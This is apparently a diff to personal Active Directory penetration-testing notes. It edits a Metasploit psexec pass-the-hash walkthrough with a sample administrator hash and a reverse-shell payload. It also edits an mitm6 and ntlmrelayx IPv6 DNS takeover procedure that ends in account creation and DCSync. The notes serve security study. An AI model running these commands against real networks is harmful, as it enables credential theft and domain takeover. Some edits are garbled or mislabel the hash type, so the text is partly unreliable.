@@ -137,11 +137,10 @@ Obtaining an interactive command-line session on a compromised Active Directory 
 > use `exploit/windows/smb/psexec`
 > set payload `windows/x64/meterpreter/reverse_tcp` - as most of the systems will be x64
 
-1. unset SMBDomain <domain_>
-	here: ECORP.local
+1. unset SMBDomain
 2. set SMBUser <local_administrator>
 	here: administrator
-3. set SMBPass <NTLM_hash>
+3. set SMBPass <NTLMv1_hash>
 	here: `aad3b435b51404eeaad3b435b51404ee:28b05f658b04a75ea881fb1124ee2f61`
 	since: Administrator:500:==🟡aad3b435b51404eeaad3b435b51404ee==:==🟢28b05f658b04a75ea881fb1124ee2f61==:::
 	Yellow - LM hash
@@ -179,12 +178,19 @@ Exploiting **misconfigured IPv6** implementations in Active Directory environmen
 
 #### IPv6 DNS Takeover via mitm6
 Hands-on:
-1. Shell-1 : run : `impacket-ntlmrelayx -6 -t ldaps://<target-ip> -wh fakewpad.<domain.local> -l lootme`
+1. Shell-1 : run : `impacket-ntlmrelayx -6 -t ldaps://<DomainController-ip> -wh fakewpad.<domain.local> -l lootme`
 2. Shell-2 : run : `mitm6 -d <domain.local>` 
-3. Keep these running... And reboot the target machine once
+3. Keep these running... And reboot the target machine once... Don't Sign-in
+4. Check out the contents present in `lootme/` 
 
 > **Con of mitm6:**
 > Can cause a network outage or connectivity disruption if incorrectly configured or if the attacker-controlled DHCPv6 responses interfere with legitimate network configuration.
+
+5. Now since Sign-in is also an even so we try login via `<domain>\administrator` and `password`.
+6. This results too -
+	Creating an new user account with password as a member of domain.users group.
+	Eventually result to perform attacks like... DCSync with secretsdump.py
+
 
 #### IPv6 DNS Takeover via mitm6 - Mitigation Strategies
 
